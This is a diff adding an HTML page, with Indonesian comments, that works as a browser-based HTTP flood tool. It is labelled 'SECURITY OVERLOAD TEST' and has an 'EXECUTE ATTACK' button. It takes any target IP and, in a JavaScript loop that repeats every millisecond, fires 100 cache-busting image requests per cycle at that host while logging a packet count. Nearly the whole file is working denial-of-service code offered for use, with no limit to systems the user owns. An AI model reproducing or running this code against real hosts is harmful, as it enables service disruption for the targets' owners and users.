@@ -1,0 +1,71 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <title>TERMINAL - OVERLOAD MODE</title>
+    <style>
+        body { background: #000; color: #f00; font-family: 'Consolas', monospace; text-align: center; overflow: hidden; }
+        .box { border: 2px solid #f00; margin: 50px auto; width: 450px; padding: 20px; box-shadow: 0 0 20px #f00; background: #050000; }
+        input { background: #000; border: 1px solid #f00; color: #f00; padding: 10px; width: 70%; margin: 10px; font-size: 1.2rem; text-align: center; }
+        button { background: #f00; color: #000; border: none; padding: 15px 30px; cursor: pointer; font-weight: bold; width: 100%; font-size: 1rem; }
+        button:active { background: #fff; }
+        #log { font-size: 0.7rem; color: #ff5555; text-align: left; height: 150px; overflow: hidden; margin-top: 20px; border-top: 1px solid #300; }
+        .glitch { animation: shake 0.1s infinite; font-weight: bold; color: #f00; }
+        @keyframes shake { 0% { transform: translate(1px, 1px); } 50% { transform: translate(-1px, -1px); } 100% { transform: translate(1px, -1px); } }
+    </style>
+</head>
+<body>
+
+    <div class="box">
+        <h2 class="glitch">SECURITY OVERLOAD TEST</h2>
+        <p style="font-size: 0.8rem;">PROTOCOL: HTTP_IMAGE_FLOOD</p>
+        
+        <input type="text" id="ip" placeholder="TARGET IP (e.g 192.168.1.x)">
+        <button id="btn" onclick="toggle()">EXECUTE ATTACK</button>
+
+        <div id="log"></div>
+    </div>
+
+    <script>
+        let fire = false;
+        let count = 0;
+        const log = document.getElementById('log');
+        const btn = document.getElementById('btn');
+
+        function toggle() {
+            fire = !fire;
+            if (fire) {
+                btn.innerText = "STOPPING...";
+                btn.style.background = "#555";
+                attack();
+            } else {
+                location.reload(); // Refresh untuk stop total semua koneksi browser
+            }
+        }
+
+        function attack() {
+            if (!fire) return;
+            const target = document.getElementById('ip').value;
+            
+            // Mengirim 100 request sekaligus per putaran
+            for (let i = 0; i < 100; i++) {
+                let img = new Image();
+                // Random query string agar tidak kena cache browser
+                img.src = `http://${target}/?force=${Math.random() * 1000000}`;
+                
+                img.onerror = function() {
+                    count++;
+                    if (count % 100 === 0) {
+                        const line = document.createElement('div');
+                        line.innerText = `[+] SENT 100 PKTS TO ${target} | TOTAL: ${count}`;
+                        log.prepend(line);
+                    }
+                };
+            }
+            
+            // Looping secepat mungkin tanpa delay besar
+            setTimeout(attack, 1);
+        }
+    </script>
+</body>
+</html>
